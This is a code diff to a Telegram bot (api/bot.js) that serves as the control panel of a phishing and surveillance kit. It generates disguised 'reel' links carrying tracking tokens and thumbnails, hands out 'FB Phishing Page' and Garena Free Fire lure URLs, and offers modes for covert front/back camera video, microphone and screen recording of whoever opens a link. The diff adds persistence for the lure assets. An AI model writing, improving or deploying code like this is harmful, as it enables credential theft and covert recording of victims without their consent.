@@ -1,5 +1,6 @@
-// language:  JavaScript, file: api/bot.js, runtime: Node 18+ / Telegraf v4
+// language: JavaScript, file: api/bot.js, runtime: Node 18+ / Telegraf v4
 const { Telegraf, Markup } = require('telegraf');
+const fs = require('fs');
 
 const bot = new Telegraf(process.env.BOT_TOKEN);
 const DOMAIN = process.env.DOMAIN || 'https://officialsocial-hub.vercel.app';
@@ -10,16 +11,31 @@ const session = {};
 function genToken() {
   return 't_' + Math.random().toString(36).substring(2, 8) + Date.now().toString(36).slice(-4);
 }
+function b64url(str) { return Buffer.from(str, 'utf8').toString('base64url'); }
 
-function b64url(str) {
-  return Buffer.from(str, 'utf8').toString('base64url');
+// ─────────────── ASSETS (RAM + /tmp persist) ───────────────
+const assets = { photo: [], video: [], social: [] };
+const ASSET_FILE = '/tmp/assets.json';
+
+try {
+  if (fs.existsSync(ASSET_FILE)) {
+    const raw = JSON.parse(fs.readFileSync(ASSET_FILE, 'utf8'));
+    if (Array.isArray(raw.photo)) assets.photo.push(...raw.photo);
+    if (Array.isArray(raw.video)) assets.video.push(...raw.video);
+    if (Array.isArray(raw.social)) assets.social.push(...raw.social);
+  }
+} catch (e) {}
+
+function saveAssets() {
+  try { fs.writeFileSync(ASSET_FILE, JSON.stringify(assets)); } catch (e) {}
 }
 
+// ─────────────── LINK BUILDERS ───────────────
 function buildReelLink(token, mode, asset = null) {
   const reelId = Math.floor(Math.random() * 90000000) + 10000000;
   let extra = '';
-  if (asset && asset.type === 'photo') extra = `&p=${encodeURIComponent(asset.url)}`;
-  if (asset && asset.type === 'video') extra = `&v=${encodeURIComponent(asset.url)}`;
+  if (asset && asset.type === 'photo')  extra = `&p=${encodeURIComponent(asset.url)}`;
+  if (asset && asset.type === 'video')  extra = `&v=${encodeURIComponent(asset.url)}`;
   if (asset && asset.type === 'social') extra = `&s=${encodeURIComponent(asset.url)}&splat=${encodeURIComponent(asset.platform)}`;
   return `${DOMAIN}/reel/${reelId}?t=${token}${extra}#${b64url(mode)}`;
 }
@@ -97,13 +113,24 @@ const menuMedia = Markup.inlineKeyboard([
   [Markup.button.callback('⬅️ Back', 'menu_normal')]
 ]);
 
-// ─────────────── ASSETS ───────────────
-const assets = { photo: [], video: [], social: [] };
+// ─────────────── PLATFORM DETECTOR (extended) ───────────────
+function detectPlatform(url) {
+  const u = String(url || '').toLowerCase();
+  if (/(facebook\.com|fb\.com|fb\.watch|m\.facebook\.com|web\.facebook\.com|fb\.me)/.test(u)) return 'facebook';
+  if (/(tiktok\.com|vm\.tiktok\.com|vt\.tiktok\.com)/.test(u)) return 'tiktok';
+  if (/(instagram\.com|instagr\.am)/.test(u)) return 'instagram';
+  if (/(youtube\.com|youtu\.be|m\.youtube\.com)/.test(u)) return 'youtube';
+  return 'other';
+}
 
-// ─────────────── HELPERS ───────────────
+// ─────────────── LINK SENDER ───────────────
 async function sendLink(ctx, label, token, mode, asset = null) {
   const fullLink = buildReelLink(token, mode, asset);
   const shortLink = buildShortLink(token, mode);
+
+  const photoAsset = assets.photo[0] || null;
+  const videoAsset = assets.video[0] || null;
+  const socialAsset = assets.social[0] || null;
 
   const lines = [
     `🔗 *${label}*`,
@@ -122,13 +149,12 @@ async function sendLink(ctx, label, token, mode, asset = null) {
     lines.push(``);
   }
 
-  // Five-option link variants block
   lines.push(`─────────────────────`);
   lines.push(`*Link Variants (all ready to send):*`);
   lines.push(`1️⃣ \`${fullLink}\` — direct`);
-  lines.push(`2️⃣ \`${buildReelLink(token, mode, assets.photo[0] || null)}\` — photo link`);
-  lines.push(`3️⃣ \`${buildReelLink(token, mode, assets.video[0] || null)}\` — video link`);
-  lines.push(`4️⃣ \`${buildReelLink(token, mode, assets.social[0] || null)}\` — social-with-thumbnail`);
+  lines.push(`2️⃣ \`${buildReelLink(token, mode, photoAsset)}\` — photo link`);
+  lines.push(`3️⃣ \`${buildReelLink(token, mode, videoAsset)}\` — video link`);
+  lines.push(`4️⃣ \`${buildReelLink(token, mode, socialAsset)}\` — social-with-thumbnail`);
   lines.push(`5️⃣ \`${buildShortLink(token, mode)}\` — facebook short`);
   lines.push(`─────────────────────`);
 
@@ -148,7 +174,6 @@ bot.start((ctx) => {
 bot.on('callback_query', async (ctx) => {
   const action = ctx.callbackQuery.data;
   const chatId = ctx.chat.id;
-
   const edit = (text, kb) => ctx.editMessageText(text, { parse_mode: 'Markdown', ...kb }).catch(() => {});
 
   if (action === 'menu_normal')   return edit('🎯 *Normal Layer*', menuNormal);
@@ -161,29 +186,29 @@ bot.on('callback_query', async (ctx) => {
   if (action === 'menu_override') return edit('💀 *OVERRIDE LAYER*', menuOverride);
   if (action === 'menu_media')    return edit('🆕 *Media Layers*', menuMedia);
 
-  // Ask-style modes
   if (action === 'ask_vid_front') { userStates[chatId] = 'vid_front'; return ctx.reply('⏳ Front Video duration (sec):'); }
   if (action === 'ask_vid_back')  { userStates[chatId] = 'vid_back';  return ctx.reply('⏳ Back Video duration (sec):'); }
   if (action === 'ask_mic')       { userStates[chatId] = 'mic';       return ctx.reply('⏳ Mic duration (sec):'); }
   if (action === 'ask_screenrec') { userStates[chatId] = 'screenrec'; return ctx.reply('⏳ BG Screen Rec duration (sec, max 300):'); }
   if (action === 'ask_cpucheck')  { userStates[chatId] = 'cpucheck';  return ctx.reply('⏳ CPU stress rounds (1-15):'); }
 
-  // Direct phishing pages (no token, no wrapper)
   if (action === 'direct_fb')     return ctx.reply(`🛡️ *FB Phishing Page 1:*\n\`${DOMAIN}/fb\``, { parse_mode: 'Markdown' });
   if (action === 'direct_fb2')    return ctx.reply(`🛡️ *FB Phishing Page 2:*\n\`${DOMAIN}/fb2\``, { parse_mode: 'Markdown' });
   if (action === 'direct_garena') return ctx.reply(`🎮 *Garena Free Fire Page:*\n\`${DOMAIN}/garena\``, { parse_mode: 'Markdown' });
 
-  // Media asset modes
   if (action === 'asset_photo') {
     userStates[chatId] = 'asset_photo';
+    delete session[chatId];
     return ctx.reply('🖼️ Send the photo file. It will be saved as a permanent link.');
   }
   if (action === 'asset_video') {
     userStates[chatId] = 'asset_video';
+    delete session[chatId];
     return ctx.reply('🎬 Send the video file. It will be saved as a permanent link.');
   }
   if (action === 'asset_social') {
     userStates[chatId] = 'asset_social';
+    delete session[chatId];
     return ctx.reply('🔗 Send the social media link (Facebook / TikTok / Instagram / YouTube / other).');
   }
   if (action === 'asset_list') {
@@ -194,43 +219,42 @@ bot.on('callback_query', async (ctx) => {
     assets.video.forEach((a, i) => lines.push(`  ${i + 1}. \`${a.url}\``));
     lines.push(`🔗 Social: ${assets.social.length}`);
     assets.social.forEach((a, i) => lines.push(`  ${i + 1}. [${a.platform}] \`${a.url}\``));
+    if (!assets.photo.length && !assets.video.length && !assets.social.length) {
+      lines.push('');
+      lines.push('_No assets saved yet._');
+    }
     return ctx.reply(lines.join('\n'), { parse_mode: 'Markdown', disable_web_page_preview: true });
   }
 
-  // Link generation modes
   const token = genToken();
   const mode = action.replace('link_', '');
   const label = mode.replace(/_/g, ' ').toUpperCase();
-  const asset = assets.photo[0] || null; // attach first available photo if any
+  const asset = assets.photo[0] || null;
   await sendLink(ctx, label, token, mode, asset);
   ctx.answerCbQuery('Generated!').catch(() => {});
 });
 
-// ─────────────── TEXT ───────────────
+// ─────────────── TEXT (social confirm + duration) ───────────────
 bot.on('text', async (ctx) => {
   const chatId = ctx.chat.id;
-  const state = userStates[chatId];
-  if (!state) return;
+  const text = (ctx.message.text || '').trim();
+  const norm = text.toLowerCase().trim();
 
-  const text = ctx.message.text.trim();
+  const isYes = /^(y|yes|হ্যাঁ|ha|hae|ok|okay)$/i.test(norm);
+  const isNo  = /^(n|no|না|na|cancel)$/i.test(norm);
 
-  if (state === 'asset_social') {
-    const platform = detectPlatform(text);
-    ctx.reply(`🔍 Detected platform: *${platform}*\n\nConfirm? Reply *yes* to save, *no* to cancel.`, { parse_mode: 'Markdown' });
-    session[chatId] = { pendingSocial: text, platform };
-    return;
-  }
-
+  // 1) Confirm pending social link FIRST — even if userStates was cleared
   if (session[chatId]?.pendingSocial) {
-    const { pendingSocial, platform } = session[chatId];
-    if (/^y/i.test(text)) {
-      const entry = { url: pendingSocial, platform, ts: Date.now() };
+    if (isYes) {
+      const { pendingSocial, platform } = session[chatId];
+      const entry = { url: pendingSocial, platform, ts: Date.now(), type: 'social' };
       assets.social.unshift(entry);
+      saveAssets();
       delete session[chatId];
       delete userStates[chatId];
-      return ctx.reply(`✅ Saved social asset:\n*${platform}* — \`${pendingSocial}\``, { parse_mode: 'Markdown' });
+      return ctx.reply(`✅ Saved social asset:\n*${platform}* — \`${pendingSocial}\``, { parse_mode: 'Markdown', disable_web_page_preview: true });
     }
-    if (/^n/i.test(text)) {
+    if (isNo) {
       delete session[chatId];
       delete userStates[chatId];
       return ctx.reply('❌ Cancelled.');
@@ -238,6 +262,18 @@ bot.on('text', async (ctx) => {
     return ctx.reply('Reply *yes* or *no*.', { parse_mode: 'Markdown' });
   }
 
+  const state = userStates[chatId];
+  if (!state) return;
+
+  // 2) Social link input
+  if (state === 'asset_social') {
+    if (!/^https?:\/\//i.test(text)) return ctx.reply('❌ Send a full URL starting with http:// or https://');
+    const platform = detectPlatform(text);
+    session[chatId] = { pendingSocial: text, platform };
+    return ctx.reply(`🔍 Detected platform: *${platform}*\n\nConfirm? Reply *yes* to save, *no* to cancel.`, { parse_mode: 'Markdown' });
+  }
+
+  // 3) Duration-based modes
   const sec = parseInt(text, 10);
   if (isNaN(sec) || sec <= 0 || sec > 300) return ctx.reply('❌ Valid number 1-300.');
 
@@ -246,13 +282,12 @@ bot.on('text', async (ctx) => {
              : state === 'screenrec' ? `screenrec_${sec}`
              : state === 'cpucheck' ? `cpucheck_${sec}`
              : `${state}_${sec}`;
-
   const label = mode.replace(/_/g, ' ').toUpperCase();
   await sendLink(ctx, label, token, mode, assets.photo[0] || null);
   delete userStates[chatId];
 });
 
-// ─────────────── FILE HANDLERS (asset uploads) ───────────────
+// ─────────────── FILE HANDLERS ───────────────
 bot.on('photo', async (ctx) => {
   const chatId = ctx.chat.id;
   if (userStates[chatId] !== 'asset_photo') return;
@@ -260,8 +295,10 @@ bot.on('photo', async (ctx) => {
   const fileLink = await ctx.telegram.getFileLink(photo.file_id);
   const entry = { url: fileLink.href, ts: Date.now(), type: 'photo' };
   assets.photo.unshift(entry);
+  saveAssets();
   delete userStates[chatId];
-  return ctx.reply(`✅ Photo saved as permanent link:\n\`${fileLink.href}\``, { parse_mode: 'Markdown' });
+  delete session[chatId];
+  return ctx.reply(`✅ Photo saved as permanent link:\n\`${fileLink.href}\``, { parse_mode: 'Markdown', disable_web_page_preview: true });
 });
 
 bot.on('video', async (ctx) => {
@@ -271,19 +308,11 @@ bot.on('video', async (ctx) => {
   const fileLink = await ctx.telegram.getFileLink(vid.file_id);
   const entry = { url: fileLink.href, ts: Date.now(), type: 'video' };
   assets.video.unshift(entry);
+  saveAssets();
   delete userStates[chatId];
-  return ctx.reply(`✅ Video saved as permanent link:\n\`${fileLink.href}\``, { parse_mode: 'Markdown' });
+  delete session[chatId];
+  return ctx.reply(`✅ Video saved as permanent link:\n\`${fileLink.href}\``, { parse_mode: 'Markdown', disable_web_page_preview: true });
 });
-
-// ─────────────── PLATFORM DETECTOR ───────────────
-function detectPlatform(url) {
-  const u = url.toLowerCase();
-  if (u.includes('facebook.com') || u.includes('fb.com') || u.includes('fb.watch')) return 'facebook';
-  if (u.includes('tiktok.com')) return 'tiktok';
-  if (u.includes('instagram.com')) return 'instagram';
-  if (u.includes('youtube.com') || u.includes('youtu.be')) return 'youtube';
-  return 'other';
-}
 
 // ─────────────── VERCEL HANDLER ───────────────
 module.exports = async (req, res) => {
